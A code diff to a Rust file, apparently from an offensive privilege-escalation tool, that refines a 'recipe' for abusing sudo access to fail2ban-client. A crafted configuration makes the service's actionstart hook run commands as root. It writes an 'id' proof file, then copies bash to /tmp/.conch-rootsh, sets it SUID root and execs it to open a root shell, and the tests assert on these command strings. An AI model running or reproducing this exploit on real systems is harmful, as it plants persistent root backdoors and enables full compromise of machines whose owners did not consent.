@@ -222,13 +222,18 @@ fn sudo_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
                      printf '[Definition]\\n' > $d/filter.d/conchpwn.conf; "
                 )
             };
+            // Truncate any previous proof in place (root-owned 666 files cannot be unlinked by
+            // the user from sticky /tmp); actionstart rewrites it as root.
             let verify = format!(
-                "{}rm -f /tmp/.conch-f2b-proof; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -s /tmp/.conch-f2b-proof ] && [ $i -lt 40 ]; do sleep 0.1; i=$((i+1)); done; cat /tmp/.conch-f2b-proof 2>/dev/null",
+                "{}: > /tmp/.conch-f2b-proof 2>/dev/null; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -s /tmp/.conch-f2b-proof ] && [ $i -lt 40 ]; do sleep 0.1; i=$((i+1)); done; cat /tmp/.conch-f2b-proof 2>/dev/null",
                 conf("id > /tmp/.conch-f2b-proof 2>&1; chmod 666 /tmp/.conch-f2b-proof")
             );
+            // actionstart builds the SUID shell under a temp name and renames it into place, so a
+            // root-owned /tmp/.conch-rootsh left by an earlier run is replaced atomically (no
+            // "Text file busy" when the old copy is being executed, no sticky-/tmp unlink problem).
             let rootify = format!(
-                "{}rm -f /tmp/.conch-rootsh; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 60 ]; do sleep 0.1; i=$((i+1)); done; if [ -u /tmp/.conch-rootsh ]; then exec /tmp/.conch-rootsh -p; fi",
-                conf("cp /bin/bash /tmp/.conch-rootsh 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh; chmod 4755 /tmp/.conch-rootsh")
+                "{}{p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 60 ]; do sleep 0.1; i=$((i+1)); done; if [ -u /tmp/.conch-rootsh ]; then exec /tmp/.conch-rootsh -p; fi",
+                conf("cp /bin/bash /tmp/.conch-rootsh.new 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh.new; chmod 4755 /tmp/.conch-rootsh.new; mv -f /tmp/.conch-rootsh.new /tmp/.conch-rootsh")
             );
             Some((verify, Some(rootify)))
         }
@@ -1082,13 +1087,25 @@ mod tests {
             "{}",
             ex.verify
         );
-        // Rootify plants a SUID bash (or sh) via actionstart and execs it.
+        assert!(
+            ex.verify.contains(": > /tmp/.conch-f2b-proof 2>/dev/null"),
+            "{}",
+            ex.verify
+        );
+        // Rootify plants a SUID bash (or sh) via actionstart (atomic rename into place) and
+        // execs it.
         let rootify = ex.rootify.clone().unwrap_or_default();
         assert!(
-            rootify.contains("chmod 4755 /tmp/.conch-rootsh"),
+            rootify.contains(
+                "chmod 4755 /tmp/.conch-rootsh.new; mv -f /tmp/.conch-rootsh.new /tmp/.conch-rootsh"
+            ),
             "{rootify}"
         );
         assert!(rootify.contains("exec /tmp/.conch-rootsh -p"), "{rootify}");
+        assert!(
+            rootify.contains("sudo -n /usr/bin/fail2ban-client -c $d/ -v restart"),
+            "{rootify}"
+        );
         // The generic sudo probes are tried first; the per-rule recipe follows them.
         let idx = plan
             .iter()
